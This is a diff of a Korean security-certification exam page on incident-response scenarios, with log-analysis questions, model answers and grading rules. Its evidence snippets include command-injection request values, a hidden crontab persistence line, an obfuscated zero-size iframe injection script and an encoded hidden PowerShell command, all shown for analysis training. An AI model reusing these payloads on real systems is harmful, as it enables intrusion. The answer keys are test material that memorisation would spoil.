@@ -10,14 +10,14 @@
 
 <p class="book-head">실기편 · PART 4 침해사고 분석 및 대응 · K18</p>
 <h1>침해사고 유형별 시나리오 — 문제편</h1>
-<p class="lead">단답형 18문제, 서술형 7문제, 실무형 5문제. 모든 문제에 모범답안·채점 기준·해설을 붙였다. 단답형은 인정 답안을 함께 적었다. 개념은 <a href="../concepts/k18-incident-scenarios.html">K18 개념(실습)편</a>을, 대응 절차와 포렌식 원칙은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html">필기 SECTION 28</a>을, 악성코드(Malware)와 웹을 통한 감염은 <a href="../../pilgi/vol2-concepts/s13-client-security-concept.html">필기 SECTION 13</a>을 본다. 지문의 IP 주소(Internet Protocol Address)와 도메인은 모두 문서용 예약 주소다. 별도 언급이 없으면 서버의 시간대는 KST(UTC+9)다.</p>
+<p class="lead">단답형 22문제, 서술형 8문제, 실무형 5문제. 모든 문제에 모범답안·채점 기준·해설을 붙였다. 단답형은 인정 답안을 함께 적었다. 개념은 <a href="../concepts/k18-incident-scenarios.html">K18 개념(실습)편</a>을, 대응 절차와 포렌식 원칙은 <a href="../../pilgi/vol2-concepts/s28-bcp-incident-concept.html">필기 SECTION 28</a>을, 악성코드(Malware)와 웹을 통한 감염은 <a href="../../pilgi/vol2-concepts/s13-client-security-concept.html">필기 SECTION 13</a>을 본다. 지문의 IP 주소(Internet Protocol Address)와 도메인은 모두 문서용 예약 주소다. 별도 언급이 없으면 서버의 시간대는 KST(UTC+9)다.</p>
 
 <nav class="toc">
 <strong>순서</strong>
 <ol>
-<li><a href="#p1">단답형 (01~18)</a></li>
-<li><a href="#p2">서술형 (19~25)</a></li>
-<li><a href="#p3">실무형 (26~30)</a></li>
+<li><a href="#p1">단답형 (01~22)</a></li>
+<li><a href="#p2">서술형 (23~30)</a></li>
+<li><a href="#p3">실무형 (31~35)</a></li>
 <li><a href="#p4">단답형 빠른 정답표</a></li>
 </ol>
 </nav>
@@ -26,7 +26,51 @@
 <h2 id="p1">단답형</h2>
 
 <section class="q" id="q01">
-<div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">타임라인</span><span class="tag">난이도 하</span></div>
+<div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">공격 단계</span><span class="tag">난이도 하</span></div>
+<p class="q-body">공격자가 탈취한 계정 webdev로 들어온 사고에서 서로 다른 시스템의 흔적 [가]~[다]를 모았다. [가]는 ㉠, [나]는 ㉡, [다]는 ㉢ 단계의 근거다. ㉠~㉢에 들어갈 공격 단계를 쓰시오. (초기 침투, 실행, 지속성, 권한 상승, 은폐, C&amp;C·내부 이동, 목적 달성 중에서 고른다)</p>
+<div class="q-box"><pre><code>[가] 리눅스 웹 서버 web05의 /var/spool/cron/crontabs/www-data
+*/15 * * * * /var/tmp/.s/agent &gt;/dev/null 2&gt;&amp;1
+
+[나] web05의 /var/log/auth.log
+Dec 14 02:31:07 web05 sudo:   webdev : TTY=pts/2 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash
+
+[다] 윈도우 서버 fs02의 보안 로그(출발지는 모두 198.51.100.61)
+이벤트 ID 4625  212건  02:00:03 ~ 02:09:51
+이벤트 ID 4624    1건  02:09:55</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 지속성(Persistence) ㉡ 권한 상승(Privilege Escalation) ㉢ 초기 침투</p>
+<p>인정 답안: ㉠ "지속성 유지". ㉢ "초기 접근", "침투".</p>
+<p>채점 기준(3점): 각 1점.</p>
+<p>해설: 지속성은 재부팅이나 프로세스 종료 뒤에도 공격자가 다시 접근하거나 악성코드(Malware)가 다시 실행되게 하는 장치다. [가]는 웹 서버 계정의 crontab에 숨김 디렉터리의 실행 파일을 15분마다 돌리는 줄이 들어간 것이므로, 프로세스를 죽여도 15분 안에 되살아난다. 권한 상승은 일반 사용자나 서비스 계정의 권한에서 관리자 권한을 얻어 내는 것이다. [나]는 webdev가 sudo로 root 권한의 bash(<code>USER=root ; COMMAND=/bin/bash</code>)를 띄운 기록이다. [다]의 4625는 로그온 실패, 4624는 로그온 성공이다. 같은 출발지에서 10분 동안 실패가 212번 이어지다 성공했으므로 무차별 대입 공격(Brute-force Attack) 뒤의 침투, 곧 초기 침투의 근거다. 다만 흔적 하나로 결론 내리지 않는다. [다]의 출발지·계정·시각이 그 뒤 기록(실행·지속성)과 이어지는지 확인해야 한 사건의 단계로 묶을 수 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q02">
+<div class="q-head"><span class="q-no">02</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">사고 유형 판별</span><span class="tag">난이도 하</span></div>
+<p class="q-body">세 사고에서 처음 잡힌 단서와 추가 조사로 확인한 결정적 근거다. ㉠~㉢ 각 사고의 시나리오 이름을 쓰시오.</p>
+<div class="q-box"><pre><code>㉠ 첫 단서: 메일 서버 mail02(웹메일 PHP)에서 203.0.113.81:9443으로 나가는 연결 경보
+   결정적 근거: php-fpm 작업 프로세스의 자식으로 sh가 돌고, 그 sh의 fd 0·1·2가
+               모두 같은 소켓(10.0.0.40:51388 → 203.0.113.81:9443)을 가리킨다
+
+㉡ 첫 단서: 경계 방화벽 세션 표에는 file01의 외부 연결이 있는데 file01에서 실행한 netstat에는 없다
+   결정적 근거: 읽기 전용 매체의 정적 도구로 보면 그 연결과 프로세스가 보이고,
+               /etc/ld.so.preload에 처음 보는 라이브러리 경로가 적혀 있다
+
+㉢ 첫 단서: 사내 PC의 EDR 경보, 프록시 로그에 application/x-msdownload 응답
+   결정적 근거: 요리 블로그 첫 페이지를 받은 지 2초 안에 사용자가 요청하지 않은 도메인 →
+               랜딩 페이지 → 실행 파일 요청이 이어지고, 그 실행 파일의 부모 프로세스가 브라우저다</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 리버스 셸(Reverse Shell) ㉡ 루트킷(Rootkit) ㉢ 드라이브 바이 다운로드(Drive-by Download)</p>
+<p>인정 답안: ㉡ "라이브러리 선적재형 루트킷". 원어로 쓴 답도 인정한다.</p>
+<p>채점 기준(3점): 각 1점. ㉢을 "워터링 홀(Watering Hole)"로 쓰면 0점(표적 집단을 골랐다는 근거가 없다).</p>
+<p>해설: ㉠ 리버스 셸은 침해된 시스템이 공격자가 기다리는 주소로 먼저 연결을 열고 그 연결에 셸의 표준 입력·출력·오류를 붙여 넘겨주는 방식이다. 웹 응용의 작업 프로세스가 셸의 부모이고, 셸의 fd 0·1·2가 외부 소켓이라는 것이 결정적이다. ㉡ 루트킷은 침입 뒤 관리자 권한으로 시스템 도구의 결과를 조작해 자신의 존재를 숨긴다. 외부 장비나 신뢰 도구에는 보이는 것이 시스템 명령에만 안 보이는 "관점의 차이"가 첫 단서이고, 선적재 라이브러리 같은 숨기는 장치가 결정적 근거다. ㉢ 드라이브 바이 다운로드는 방문만으로, 사용자 승인 없이 브라우저·플러그인의 취약점(Vulnerability)을 통해 악성코드가 내려받아져 실행되는 공격이다. 사람이 클릭할 수 없는 짧은 시간 안의 연쇄 요청과 "브라우저가 부모인 실행 파일"이 근거다. 워터링 홀은 감염 방식이 아니라 표적 선택 방식을 가리키는 이름이므로, 같은 조직 여러 사람이 같은 업계 사이트를 거쳐 감염됐다거나 표적 IP에만 공격 코드가 전달됐다는 근거가 있을 때 쓴다.</p>
+</details>
+</section>
+
+<section class="q" id="q03">
+<div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">타임라인</span><span class="tag">난이도 하</span></div>
 <p class="q-body">관제 시스템 경보의 시각이 다음과 같이 기록되어 있다. 이 시각을 한국 표준시(KST)로 바꾸어 "YYYY-MM-DD hh:mm:ss" 형식으로 쓰시오.</p>
 <div class="q-box"><pre><code>2026-12-10T16:22:40Z host=web07 rule="Outbound connection from web server account" dst=203.0.113.66:8080</code></pre></div>
 <div class="write-lines"></div>
@@ -38,8 +82,25 @@
 </details>
 </section>
 
-<section class="q" id="q02">
-<div class="q-head"><span class="q-no">02</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">auditd</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q04">
+<div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">체류 시간</span><span class="tag">난이도 중</span></div>
+<p class="q-body">웹 서버 web05(서버 시간대 KST) 사고에서 뽑은 두 기록이다. ㉠ 공격자가 침입한 때부터 탐지될 때까지 걸린 시간을 가리키는 용어를 쓰고, ㉡ [가]를 침입, [나]를 탐지로 보아 그 시간을 "○분 ○초"로 쓰시오.</p>
+<div class="q-box"><pre><code>[가] /var/log/apache2/access.log (처음으로 명령 삽입이 성공한 요청)
+198.51.100.33 - - [14/Dec/2026:23:48:19 +0900] "GET /admin/backup.php?f=a.tar%3Bid HTTP/1.1" 200 512 "-" "curl/8.5.0"
+
+[나] 관제 시스템(SIEM) 경보
+2026-12-14T15:31:02Z host=web05 rule="Web server account spawned shell" process=sh pid=7731</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ 체류 시간 ㉡ 42분 43초</p>
+<p>인정 답안: ㉠ "Dwell Time". ㉡ "2563초".</p>
+<p>채점 기준(3점): ㉠ 1점, ㉡ 2점. ㉡에서 [나]를 KST로 바꾸지 않아 음수가 되거나 "8시간 17분 17초"처럼 쓰면 ㉡ 0점.</p>
+<p>해설: [나]의 끝 Z는 UTC다. 15:31:02Z에 9시간을 더하면 24:31:02, 곧 12월 15일 00:31:02 KST다. [가]는 오프셋 +0900이 붙은 KST이므로 그대로 12월 14일 23:48:19다. 23:48:19에서 자정까지 11분 41초, 자정에서 00:31:02까지 31분 2초, 합해서 42분 43초다. 날짜만 보면 [나]가 [가]보다 앞서 보이지만, 시간대를 맞추면 침입 뒤 약 43분 만에 탐지된 것이다. 체류 시간(Dwell Time)은 침입에서 탐지까지 걸린 시간으로, 길수록 공격자가 지속성 장치를 심고 내부로 옮겨 갈 시간이 많았다는 뜻이고, 복구할 때 그만큼 더 오래된 백업이 필요하다. 타임라인은 파일의 줄 순서가 아니라 기록된 시각으로 정렬한다. 웹 서버 접근 로그(Access Log)의 <code>%t</code>는 요청을 받은 시각이지만 로그 줄은 응답이 끝난 뒤 쓰이므로, 오래 걸린 요청의 줄은 파일에서 뒤늦게 나타날 수 있다.</p>
+</details>
+</section>
+
+<section class="q" id="q05">
+<div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">auditd</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
 <p class="q-body">웹 서버(Apache, 실행 계정 apache·UID 48)에 프로그램 실행 감사 규칙을 걸어 두고 다음 두 기록을 얻었다. ㉠ <code>auid=4294967295</code>가 뜻하는 것을 쓰고, ㉡ 두 줄 가운데 사람이 로그인한 뒤 실행한 것으로 보이는 줄의 기호와 그렇게 판단한 근거를 쓰시오.</p>
 <div class="q-box"><pre><code>[가] type=SYSCALL msg=audit(1796912345.042:15530): arch=c000003e syscall=59 success=yes exit=0 ... ppid=1410 pid=6233 auid=4294967295 uid=48 gid=48 euid=48 ... tty=(none) ses=4294967295 comm="bash" exe="/usr/bin/bash" key="apache_exec"
 [나] type=SYSCALL msg=audit(1796912611.730:15602): arch=c000003e syscall=59 success=yes exit=0 ... ppid=7702 pid=7718 auid=1001 uid=48 gid=48 euid=48 ... tty=pts1 ses=12 comm="bash" exe="/usr/bin/bash" key="apache_exec"</code></pre></div>
@@ -52,21 +113,21 @@
 </details>
 </section>
 
-<section class="q" id="q03">
-<div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">감사 규칙</span><span class="tag">난이도 중</span></div>
-<p class="q-body">02번의 두 기록을 남긴 감사 규칙이다. 웹 서버 계정(유효 UID 48)이 프로그램을 실행할 때만 기록하고, 나중에 그 기록만 골라 볼 수 있게 이름표를 붙였다. 빈칸 ㉠·㉡에 들어갈 내용을 쓰고, ㉢ 이 규칙을 재부팅 뒤에도 유지하려면 어느 디렉터리의 규칙 파일에 넣는지 쓰시오.</p>
+<section class="q" id="q06">
+<div class="q-head"><span class="q-no">06</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">감사 규칙</span><span class="tag">난이도 중</span></div>
+<p class="q-body">05번의 두 기록을 남긴 감사 규칙이다. 웹 서버 계정(유효 UID 48)이 프로그램을 실행할 때만 기록하고, 나중에 그 기록만 골라 볼 수 있게 이름표를 붙였다. 빈칸 ㉠·㉡에 들어갈 내용을 쓰고, ㉢ 이 규칙을 재부팅 뒤에도 유지하려면 어느 디렉터리의 규칙 파일에 넣는지 쓰시오.</p>
 <div class="q-box"><pre><code># auditctl -a always,exit -F arch=b64 -S ( ㉠ ) -F euid=48 ( ㉡ ) apache_exec</code></pre></div>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span> ㉠ execve ㉡ -k ㉢ /etc/audit/rules.d/</p>
 <p>인정 답안: ㉠ "59"(<code>-S</code>는 호출 번호도 받는다. arch=b64에서 59가 execve다). ㉡ "-F key=". ㉢ "/etc/audit/rules.d/ 아래의 .rules 파일", 규칙 디렉터리를 쓰지 않는 옛 방식의 "/etc/audit/audit.rules".</p>
 <p>채점 기준(3점): 빈칸마다 1점. ㉠에 exec, fork, clone을 쓰면 0점.</p>
-<p>해설: <code>-a always,exit</code>는 시스템 호출(System Call)이 끝날 때 항상 기록, <code>-F arch=b64</code>는 64비트 호출 번호표를 쓰라는 조건, <code>-S execve</code>는 프로그램을 실행하는 호출, <code>-F euid=48</code>은 유효 사용자 조건, <code>-k</code>는 검색용 이름표(key)다. 그래서 02번 기록 끝에 <code>key="apache_exec"</code>가 붙었고, <code>ausearch -k apache_exec</code>로 이 규칙의 기록만 뽑는다. 02번의 <code>arch=c000003e syscall=59</code>는 x86-64의 59번, 곧 execve다. 호출 번호는 아키텍처마다 다르므로(32비트 x86의 execve는 11번) 규칙에 arch를 함께 적는다. <code>auditctl</code>로 넣은 규칙은 메모리에만 있어 재부팅하면 사라진다.</p>
+<p>해설: <code>-a always,exit</code>는 시스템 호출(System Call)이 끝날 때 항상 기록, <code>-F arch=b64</code>는 64비트 호출 번호표를 쓰라는 조건, <code>-S execve</code>는 프로그램을 실행하는 호출, <code>-F euid=48</code>은 유효 사용자 조건, <code>-k</code>는 검색용 이름표(key)다. 그래서 05번 기록 끝에 <code>key="apache_exec"</code>가 붙었고, <code>ausearch -k apache_exec</code>로 이 규칙의 기록만 뽑는다. 05번의 <code>arch=c000003e syscall=59</code>는 x86-64의 59번, 곧 execve다. 호출 번호는 아키텍처마다 다르므로(32비트 x86의 execve는 11번) 규칙에 arch를 함께 적는다. <code>auditctl</code>로 넣은 규칙은 메모리에만 있어 재부팅하면 사라진다.</p>
 </details>
 </section>
 
-<section class="q" id="q04">
-<div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">웹 로그</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q07">
+<div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">웹 로그</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
 <p class="q-body">CentOS 계열 서버(웹 계정 apache, UID 48)의 다음 접근 로그에서 ㉠ <code>%7C</code>를 디코딩한 문자와 ㉡ 이 요청이 시도한 공격의 이름을 쓰시오.</p>
 <div class="q-box"><pre><code>203.0.113.58 - - [10/Dec/2026:22:05:31 +0900] "GET /cgi-bin/whois.cgi?q=example.org%7Cid HTTP/1.1" 200 48 "-" "Go-http-client/1.1"</code></pre></div>
 <div class="write-lines"></div>
@@ -78,8 +139,8 @@
 </details>
 </section>
 
-<section class="q" id="q05">
-<div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">iptables</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q08">
+<div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">iptables</span><span class="tag">난이도 중</span></div>
 <p class="q-body">웹 서버(웹 계정 UID 48, DB 10.0.1.30:5432, 내부 DNS 10.0.1.2)의 아웃바운드를 허용 목록으로 바꾸려고, 기본 정책이 ACCEPT이고 규칙이 비어 있던 OUTPUT 체인에 다음 규칙을 차례로 넣었다. 적용 직후 ㉠ 웹 사이트가 방문자에게 응답하지 못하게 되었고, ㉡ 차단된 연결 시도가 커널 로그에 하나도 남지 않았다. ㉠·㉡ 각각의 원인과 고치는 방법을 쓰시오.</p>
 <div class="q-box"><pre><code>iptables -A OUTPUT -o lo -j ACCEPT
 iptables -A OUTPUT -m owner --uid-owner 48 -p tcp -d 10.0.1.30 --dport 5432 -j ACCEPT
@@ -95,8 +156,8 @@ iptables -A OUTPUT -m owner --uid-owner 48 -j LOG --log-prefix "WEB-OUT-DENY " -
 </details>
 </section>
 
-<section class="q" id="q06">
-<div class="q-head"><span class="q-no">06</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">리버스 셸</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q09">
+<div class="q-head"><span class="q-no">09</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">리버스 셸</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
 <p class="q-body">인바운드 연결은 모두 막혀 있던 서버에서 리버스 셸이 성립했다. 같은 공격의 다음 시도가 성공하지 못하게 하려고 서버가 밖으로 여는 연결을 업무상 필요한 목적지로만 제한하는 통제의 이름을 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -107,8 +168,8 @@ iptables -A OUTPUT -m owner --uid-owner 48 -j LOG --log-prefix "WEB-OUT-DENY " -
 </details>
 </section>
 
-<section class="q" id="q07">
-<div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프로세스 점검</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q10">
+<div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프로세스 점검</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
 <p class="q-body">서버 app02에서 시스템 명령과 읽기 전용 매체의 정적 도구(busybox)로 다음 결과를 얻었다. 시스템의 ps 실행 파일은 패키지 해시 대조에서 배포본과 같았다. ㉠ PID 4415를 커널 스레드가 아니라고 판단하는 근거를 쓰고, ㉡ ps 실행 파일이 그대로인데도 시스템 ps에서 이 프로세스가 사라지게 만들 수 있는 설정 파일의 경로를 쓰시오.</p>
 <div class="q-box"><pre><code># ps -p 4415 -o pid,user,comm
     PID USER     COMMAND
@@ -125,8 +186,8 @@ lrwxrwxrwx    1 root     root             0 Dec 10 11:02 /proc/4415/exe -&gt; /d
 </details>
 </section>
 
-<section class="q" id="q08">
-<div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">커널 오염 값</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q11">
+<div class="q-head"><span class="q-no">11</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">커널 오염 값</span><span class="tag">난이도 중</span></div>
 <p class="q-body"><code>/proc/sys/kernel/tainted</code>의 값이 12801이다. 이 값을 이루는 비트 값을 큰 것부터 모두 쓰시오. (비트 0 = 1: 독점 라이선스 모듈, 비트 9 = 512: 커널 경고 발생, 비트 12 = 4096: 소스 트리 밖 모듈, 비트 13 = 8192: 서명 없는 모듈)</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -137,8 +198,8 @@ lrwxrwxrwx    1 root     root             0 Dec 10 11:02 /proc/4415/exe -&gt; /d
 </details>
 </section>
 
-<section class="q" id="q09">
-<div class="q-head"><span class="q-no">09</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">커널 메시지</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q12">
+<div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">커널 메시지</span><span class="tag">난이도 중</span></div>
 <p class="q-body">다음 결과에서 의심 모듈이 적재된 시각을 "MM-DD hh:mm:ss"로 쓰시오. (초 아래는 버린다)</p>
 <div class="q-box"><pre><code># uptime -s
 2026-12-06 22:41:17
@@ -153,8 +214,8 @@ lrwxrwxrwx    1 root     root             0 Dec 10 11:02 /proc/4415/exe -&gt; /d
 </details>
 </section>
 
-<section class="q" id="q10">
-<div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프록시 로그</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q13">
+<div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프록시 로그</span><span class="tag">난이도 중</span></div>
 <p class="q-body">다음은 Squid 기본 형식 로그의 한 줄이다. ㉠ 둘째 열(1312)이 나타내는 것을 단위와 함께 쓰고, ㉡ 이 요청이 시작된 시각을 유닉스 시각으로 소수 셋째 자리까지 쓰시오.</p>
 <div class="q-box"><pre><code>1796905260.884   1312 10.30.7.18 TCP_MISS/200 186410 GET http://203.0.113.140/f/scan_1210.pdf - HIER_DIRECT/203.0.113.140 application/x-msdownload</code></pre></div>
 <div class="write-lines"></div>
@@ -162,13 +223,13 @@ lrwxrwxrwx    1 root     root             0 Dec 10 11:02 /proc/4415/exe -&gt; /d
 <p><span class="ans-key">모범답안</span> ㉠ 요청 처리에 걸린 시간(밀리초) ㉡ 1796905259.572</p>
 <p>인정 답안: ㉠ "응답 시간(ms)", "경과 시간 1.312초". ㉡ "1796905260.884 − 1.312 = 1796905259.572".</p>
 <p>채점 기준(3점): 각 1.5점. ㉠에서 단위가 빠지면 0.75점. ㉡에서 1312를 초로 보고 빼면(1796903948.884) 0점, 첫째 열을 그대로 시작 시각으로 쓰면 0점.</p>
-<p>해설: Squid의 기본(native) 접근 로그(Access Log)는 시각, 처리 시간(ms), 클라이언트 IP, 캐시 결과/HTTP(HyperText Transfer Protocol) 상태 코드(Status Code), 바이트 수, 메서드, URL, 사용자, 계층 코드/서버 IP, Content-Type 순이다. 첫째 열은 요청을 받은 시각이 아니라 처리가 끝나 로그에 쓰인 시각(유닉스 시각[Unix Time], 초.밀리초)이다. 그래서 요청이 시작된 시각은 첫째 열에서 둘째 열(밀리초를 초로 바꾼 1.312초)을 뺀 값이다. 줄 사이의 간격은 보통 첫째 열끼리 빼서 재고, 이처럼 시작 시각이 필요한 것은 단말 기록 같은 다른 출처의 사건과 앞뒤를 맞출 때다. 웹 서버의 Combined 형식과 달리 Referer가 없으므로 페이지 사이의 연결은 시각 간격으로 추정한다. 이 줄은 이름이 .pdf인데 Content-Type이 윈도우 실행 파일이라는 점도 함께 읽어야 한다(11번).</p>
+<p>해설: Squid의 기본(native) 접근 로그(Access Log)는 시각, 처리 시간(ms), 클라이언트 IP, 캐시 결과/HTTP(HyperText Transfer Protocol) 상태 코드(Status Code), 바이트 수, 메서드, URL, 사용자, 계층 코드/서버 IP, Content-Type 순이다. 첫째 열은 요청을 받은 시각이 아니라 처리가 끝나 로그에 쓰인 시각(유닉스 시각[Unix Time], 초.밀리초)이다. 그래서 요청이 시작된 시각은 첫째 열에서 둘째 열(밀리초를 초로 바꾼 1.312초)을 뺀 값이다. 줄 사이의 간격은 보통 첫째 열끼리 빼서 재고, 이처럼 시작 시각이 필요한 것은 단말 기록 같은 다른 출처의 사건과 앞뒤를 맞출 때다. 웹 서버의 Combined 형식과 달리 Referer가 없으므로 페이지 사이의 연결은 시각 간격으로 추정한다. 이 줄은 이름이 .pdf인데 Content-Type이 윈도우 실행 파일이라는 점도 함께 읽어야 한다(14번).</p>
 </details>
 </section>
 
-<section class="q" id="q11">
-<div class="q-head"><span class="q-no">11</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">확장자 위장</span><span class="tag">난이도 중</span></div>
-<p class="q-body">10번 로그의 scan_1210.pdf를 확보해 파일의 처음 두 바이트를 확인하려 한다. 이 파일이 윈도우 실행 파일이라면 처음 두 바이트는 무엇인지 16진수와 ASCII 문자로 쓰시오.</p>
+<section class="q" id="q14">
+<div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">확장자 위장</span><span class="tag">난이도 중</span></div>
+<p class="q-body">13번 로그의 scan_1210.pdf를 확보해 파일의 처음 두 바이트를 확인하려 한다. 이 파일이 윈도우 실행 파일이라면 처음 두 바이트는 무엇인지 16진수와 ASCII 문자로 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span> 4D 5A ("MZ")</p>
@@ -178,8 +239,8 @@ lrwxrwxrwx    1 root     root             0 Dec 10 11:02 /proc/4415/exe -&gt; /d
 </details>
 </section>
 
-<section class="q" id="q12">
-<div class="q-head"><span class="q-no">12</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">경유지 분석</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q15">
+<div class="q-head"><span class="q-no">15</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">경유지 분석</span><span class="tag">난이도 중</span></div>
 <p class="q-body">협회 사이트 운영자가 변조 여부를 조사해 다음 두 기록을 찾았다. ㉠ [가]의 코드가 방문자 브라우저에서 하는 일과 방문자 화면에 아무것도 보이지 않는 이유를 쓰고, ㉡ [나]의 파일이 서버로 올라온 것인지 서버에서 내려간 것인지를 판단 근거가 된 값과 함께 쓰고, 전송한 계정을 쓰시오.</p>
 <div class="q-box"><pre><code>[가] 첫 페이지 소스의 한 줄
 &lt;script&gt;document.write(unescape("%3Ciframe%20src%3D%22http%3A%2F%2Fad-stat.example.net%2Fv.php%3Fk%3D3%22%20width%3D%220%22%20height%3D%220%22%3E%3C%2Fiframe%3E"));&lt;/script&gt;
@@ -195,8 +256,8 @@ Wed Dec  9 02:41:18 2026 1 203.0.113.212 21904 /var/www/html/js/menu.js b _ i r 
 </details>
 </section>
 
-<section class="q" id="q13">
-<div class="q-head"><span class="q-no">13</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">공격 기법 식별</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q16">
+<div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">공격 기법 식별</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
 <p class="q-body">공격자가 특정 산업 종사자들이 자주 방문하는 협회 사이트를 변조해 두고, 그 산업에 속한 기업의 IP 대역에서 온 방문자에게만 악성 스크립트를 전달했다. 이 공격 기법의 이름을 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -207,8 +268,8 @@ Wed Dec  9 02:41:18 2026 1 203.0.113.212 21904 /var/www/html/js/menu.js b _ i r 
 </details>
 </section>
 
-<section class="q" id="q14">
-<div class="q-head"><span class="q-no">14</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">Sysmon</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q17">
+<div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">Sysmon</span><span class="tag">난이도 중</span></div>
 <p class="q-body">Sysmon 이벤트에서 ㉠ 파일 생성, ㉡ 레지스트리 값 설정, ㉢ DNS 질의를 기록하는 이벤트 ID를 각각 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -219,8 +280,8 @@ Wed Dec  9 02:41:18 2026 1 203.0.113.212 21904 /var/www/html/js/menu.js b _ i r 
 </details>
 </section>
 
-<section class="q" id="q15">
-<div class="q-head"><span class="q-no">15</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">PowerShell</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q18">
+<div class="q-head"><span class="q-no">18</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">PowerShell</span><span class="tag">난이도 중</span></div>
 <p class="q-body">다음 명령줄에서 <code>-enc</code> 뒤의 문자열은 어떤 문자 인코딩의 문자열을 어떤 방식으로 인코딩한 것인지 쓰시오.</p>
 <div class="q-box"><pre><code>powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A…</code></pre></div>
 <div class="write-lines"></div>
